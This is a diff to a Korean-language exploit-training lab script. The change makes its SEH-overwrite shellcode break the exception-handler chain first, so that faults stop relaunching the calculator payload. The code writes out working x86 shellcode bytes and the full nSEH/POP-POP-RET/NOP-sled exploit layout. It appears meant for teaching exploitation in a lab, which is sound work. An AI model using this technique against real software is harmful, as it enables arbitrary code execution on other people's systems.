@@ -292,8 +292,8 @@ def cmd_set(args):
                 if imp[0] in (swapped, (val >> 8) | ((val & 0xFF) << 24), ((val << 8) & 0xFFFFFFFF) | (val >> 24)):
                     print("    바이트 순서를 잘못 읽었다. FF 15 뒤의 4바이트를 '맨 뒤 바이트부터' 읽는다.")
                     print("    예) FF 15 00 C0 48 00  ->  00 48 C0 00  ->  0048C000")
-                print("    이 값으로 exploit 을 만들면 call 에서 예외가 나고, 그 예외가 다시 PPR 을 불러")
-                print("    셸코드가 무한 반복된다.  정답 확인: python lab.py check")
+                print("    이 값으로 exploit 을 만들면 call 에서 예외가 나서 계산기가 뜨지 않는다.")
+                print("    정답 확인: python lab.py check")
                 sys.exit(1)
         if key == "ppr" and os.path.exists(EXE):
             if not [g for g in PE(EXE).find_ppr() if g[0] == val]:
@@ -338,7 +338,13 @@ def find_exit_iat():
 
 
 def build_shellcode(iat, exit_iat=None):
-    sc = b"\x31\xc0"                              # xor  eax, eax
+    # 맨 먼저 SEH 체인을 끊는다: mov dword ptr fs:[0], 0xFFFFFFFF
+    # 체인의 첫 레코드는 여전히 우리가 덮은 것(Handler = PPR)이다. 그대로 두면 셸코드
+    # 안에서 예외가 하나라도 날 때(IAT 주소 오타, int3 등) Windows 가 PPR 을 다시 불러
+    # 셸코드가 처음부터 또 실행되고, 스택이 바닥날 때까지 계산기가 수백 개 뜬다.
+    # 체인을 끊어 두면 같은 상황에서 프로세스가 한 번 죽고 끝난다.
+    sc = b"\x64\xc7\x05\x00\x00\x00\x00\xff\xff\xff\xff"
+    sc += b"\x31\xc0"                             # xor  eax, eax
     sc += b"\x50"                                 # push eax          ; 문자열 끝 00
     sc += b"\x68calc"                             # push 'calc'
     sc += b"\x89\xe1"                             # mov  ecx, esp     ; ecx -> "calc"
@@ -346,8 +352,7 @@ def build_shellcode(iat, exit_iat=None):
     sc += b"\x51"                                 # push ecx          ; lpCmdLine
     sc += b"\xff\x15" + struct.pack("<I", iat)    # call [WinExec]
     if exit_iat:
-        # 여기서 깔끔하게 끝내지 않으면 (예: int3) 그 예외가 다시 덮인 SEH 레코드
-        # (Handler = PPR)로 가서 셸코드가 반복되고 계산기가 계속 뜬다.
+        # 깔끔하게 끝낸다. (체인을 끊어 두었으므로 예외로 끝나도 반복되지는 않는다)
         sc += b"\x6a\x00"                              # push 0            ; exit code
         sc += b"\xff\x15" + struct.pack("<I", exit_iat)  # call [ExitProcess]
     else:
@@ -382,10 +387,10 @@ def cmd_exploit(args):
     print("    +%04X  EB 06 90 90         nSEH   : jmp short +6 (Handler 4바이트를 건너뜀)" % off)
     print("    +%04X  %s         Handler: POP POP RET = %08X" % (off + 4, seh.hex(" ").upper(), ppr))
     print("    +%04X  90 * 16             NOP sled" % (off + 8))
-    print("    +%04X  셸코드 %d 바이트     WinExec(\"calc\", 1) / %s" % (
+    print("    +%04X  셸코드 %d 바이트     fs:[0] = -1 (SEH 체인 끊기) / WinExec(\"calc\", 1) / %s" % (
         off + 24, len(sc), "ExitProcess(0)" if exit_iat else "int3"))
     if not exit_iat:
-        print("    [!] ExitProcess 임포트를 못 찾아 int3 로 끝낸다. 디버거 없이 실행하면 계산기가 반복해서 뜬다.")
+        print("    [!] ExitProcess 임포트를 못 찾아 int3 로 끝낸다. 디버거 없이 실행하면 계산기가 뜬 뒤 프로세스가 예외로 죽는다.")
     print()
     hexdump(data[off:], base=off)
     print()
@@ -628,7 +633,8 @@ def cmd_trace(args):
                         if record is not None and record <= addr < record + 0x200 and info[0] != 8:
                             print("         = 셸코드(레코드 주소 + %d) 실행 중에 난 예외." % (addr - record))
                             print("           call [IAT] 가 틀린 주소 %08X 를 읽으려 했다 -> WinExec IAT 값이 틀렸다." % target)
-                            print("           이 예외도 덮인 레코드(Handler=PPR)로 가므로 셸코드가 무한 반복된다.")
+                            print("           (SEH 체인이 아직 덮인 레코드를 가리키면 이 예외가 PPR 을 다시 불러 셸코드가 반복된다.")
+                            print("            lab.py exploit 의 셸코드는 시작할 때 체인을 끊으므로 한 번 죽고 끝난다.)")
                             print("           -> python lab.py check 로 IAT 주소 확인, set iat 다시, exploit 다시")
                             result = "셸코드의 call 에서 예외 (IAT 주소 틀림)"
                             stop_after = True
